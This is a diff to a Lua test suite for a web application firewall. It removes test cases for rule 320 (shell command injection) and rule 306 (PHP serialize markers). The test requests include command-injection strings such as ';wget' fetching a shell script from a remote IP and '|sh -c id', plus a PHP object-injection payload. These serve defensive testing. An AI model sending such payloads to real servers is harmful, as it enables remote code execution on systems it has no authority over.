@@ -61,19 +61,6 @@ do
   check(r.reason:find("^WAF_PHP_WRAPPER") and r.action == "block", "GET, 2 KB query pad, php:// → 305 (" .. show(r) .. ")")
   r = run{ method = "GET", args = "pad=" .. PAD .. '&d=O:8:"stdClass":1:{s:1:"a";s:1:"b";}' }
   check(r.ids:find(",329,", 1, true), "GET, 2 KB query pad, O:8:… → 329 (" .. show(r) .. ")")
-  r = run{ method = "GET", args = "x=1;wget+http://198.51.100.4/x.sh" }
-  check(r.ids:find(",320,", 1, true) and r.action == "block", "GET ;wget+ → 320 block (" .. show(r) .. ")")
-  r = run{ method = "GET", args = "a=x|sh+-c+id" }
-  check(r.ids:find(",320,", 1, true), "GET |sh+ → 320, as |sh%20 already was (" .. show(r) .. ")")
-end
-
--- Rule 306 (serialize markers) reads the query to the request-line budget too.
--- 329 catches the same payloads first; switched off here to reach 306.
-do
-  waf.set_rule("rule_php_object_injection", "disabled")
-  local r = run{ method = "GET", args = "pad=" .. PAD .. '&d=O:8:"stdClass":1:{s:1:"a";s:1:"b";}' }
-  check(r.ids:find(",306,", 1, true), "GET, 2 KB query pad, O:8:… → 306 (" .. show(r) .. ")")
-  waf.set_rule("rule_php_object_injection", "block")
 end
 
 -- ── Negatives: legit traffic stays clean ───────────────────────────────────
@@ -102,16 +89,6 @@ do
     local r = run(t)
     check(not r.hit, "legit request " .. i .. " stays clean (" .. show(r) .. ")")
   end
-end
-
--- A `+` in the path, and a %2B in the query, are a literal plus to PHP: rule
--- 320 reads only the query's raw `+` as a space. (`;wget` itself is rule 312's
--- challenge tell, on main too.)
-do
-  local r = run{ method = "GET", uri = "/tag/c|sh+tips" }
-  check(not r.ids:find(",320,", 1, true), "a + in the path is not a space for 320 (" .. show(r) .. ")")
-  r = run{ method = "GET", args = "q=a;wget%2Bfoo" }
-  check(not r.ids:find(",320,", 1, true), "a %2B in the query is not a space for 320 (" .. show(r) .. ")")
 end
 
 -- ── Helpers ─────────────────────────────────────────────────────────────────
